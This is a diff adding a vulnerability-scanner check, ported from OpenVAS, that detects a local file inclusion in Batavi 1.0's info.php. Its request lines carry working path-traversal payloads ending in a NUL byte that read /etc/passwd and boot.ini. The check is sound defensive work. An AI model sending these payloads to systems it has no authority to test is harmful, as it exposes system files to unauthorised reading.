@@ -1,0 +1,104 @@
+# Batavi <= 1.0 info.php module local file inclusion (no CVE)
+#
+# admin/templates/pages/templates_boxes/info.php includes the file named by the module parameter, so a value of
+# ../ sequences ending in a system file and a NUL byte is read and printed (local file include).
+#
+# Detection (QoD 75, read-only): GET <dir>/admin/templates/pages/templates_boxes/info.php?module=(../ x54)etc/passwd%00
+# (and boot.ini on Windows) must come back with a passwd line ("root:...:0:0") or the "[boot loader]" section, under
+# /batavi and the site root. Control: the same request for a random absent file must carry neither. The raw request
+# goes through tcp_connect so the sequences reach the server unchanged. Only a marker name is recorded, never the file
+# content.
+#
+# Ported from OpenVAS/Greenbone NASL 2011/gb_batavi_46467.nasl (GPL-2.0-only);
+# improvements: a random-absent-file control and a verbatim request.
+uid: 2c8e5f13-7b09-4d46-a1e3-9f60d4b7c215
+name: "Batavi info.php module local file inclusion"
+description: |
+  Batavi 1.0 and earlier include the file named by the module parameter of
+  admin/templates/pages/templates_boxes/info.php without validation, which lets a remote attacker read any file
+  the web server can read.
+
+  This check requests that script under /batavi and the site root with a module value of ../ sequences ending
+  in etc/passwd (and boot.ini) followed by a NUL byte, and reports the application when the reply carries a passwd
+  line (root:...:0:0) or the boot.ini [boot loader] section. The same request for a random absent file must carry
+  neither. Only a marker name is recorded.
+cves: []
+severity: medium
+cvss: 5.0
+category: file-read
+confidence_base: 0.30
+tags: [batavi, php, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["/batavi", ""]
+      var: bd
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+
+  - id: init-bi
+    action: set_var
+    var_name: bi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/templates/pages/templates_boxes/info.php?module=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/{{rnd.name}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: pw
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/templates/pages/templates_boxes/info.php?module=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner)'
+    store_as: pw
+
+  - id: bi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{bd}}/admin/templates/pages/templates_boxes/info.php?module=../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../boot.ini%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && !ereg("root:.*:0:0", ctl.banner) && !ereg("\\[boot loader\\]", ctl.banner)'
+    store_as: bi
+
+  - id: check
+    action: script
+    code: |
+      let a = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let b = if type_of(bi.banner) == "string" { bi.banner } else { "" };
+      #{ ok: ereg("root:.*:0:0", a) || ereg("\\[boot loader\\]", b) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Batavi info.php module local file inclusion"
+        description: "A request for info.php with a module value of ../ sequences ending in a system file and a NUL byte returned the file content marker, while the same request for a random absent file did not: local files can be included."
+        remediation: "Remove or update Batavi; the module parameter must be validated against a list of known templates."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{bd}}/admin/templates/pages/templates_boxes/info.php?module=(../ x54)<system file>%00 returned a passwd line (root:...:0:0) or the boot.ini [boot loader] section; the random-file control did not"
+      stop: true
